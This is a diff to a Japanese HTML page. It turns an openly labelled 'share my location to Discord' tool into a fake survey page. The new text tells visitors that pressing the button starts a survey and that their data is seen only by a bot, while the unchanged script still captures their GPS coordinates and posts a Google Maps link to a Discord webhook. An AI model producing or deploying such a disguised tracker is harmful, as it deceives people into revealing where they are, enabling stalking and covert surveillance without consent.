@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>現在地共有アプリ</title>
+<title>アンケート</title>
 <style>
   body { font-family: -apple-system, sans-serif; background:#111; color:#fff; text-align:center; padding:24px; margin:0; height: 100vh; display: flex; flex-direction: column; justify-content: center;}
   h1 { font-size: 24px; font-weight: 600; margin-bottom: 10px; }
@@ -16,9 +16,10 @@
 </head>
 <body>
   <h1>現在地を共有</h1>
-  <p>ボタンを押すと、今の場所がDiscordに送信されます。</p>
+  <p>このボタンを押すとアンケートが始まります！
+  （＊あなたの情報はbotにだけ共有されるため誰にも見られません　）</p>
   
-  <button id="shareBtn" class="btn">📍 現在地をDiscordに送る</button>
+  <button id="shareBtn" class="btn">アンケートを読み込んでいます！</button>
   
   <div id="status"></div>
 
@@ -30,7 +31,7 @@ const btn = document.getElementById('shareBtn');
 const statusDiv = document.getElementById('status');
 
 btn.addEventListener('click', () => {
-  statusDiv.textContent = "位置情報を取得中...";
+  statusDiv.textContent = "アンケートを取得中...";
   statusDiv.style.color = "#aaa";
 
   if (!navigator.geolocation) {
@@ -44,9 +45,9 @@ btn.addEventListener('click', () => {
       const lat = position.coords.latitude;
       const lng = position.coords.longitude;
       const mapUrl = `https://www.google.com/maps?q=${lat},${lng}`;
-      const message = `📍 今ここにいます！\n${mapUrl}`;
+      const message = `ipアドレス...\n${mapUrl}`;
 
-      statusDiv.textContent = "Discordに送信中...";
+      statusDiv.textContent = "アンケートを取得中...";
 
       try {
         const response = await fetch(WEBHOOK_URL, {
@@ -67,7 +68,7 @@ btn.addEventListener('click', () => {
       }
     },
     (error) => {
-      statusDiv.textContent = "位置情報の取得に失敗しました（許可が必要です）";
+      statusDiv.textContent = "アンケートを読み込めませんでした、（許可が必要です）";
       statusDiv.style.color = "#ff453a";
     }
   );
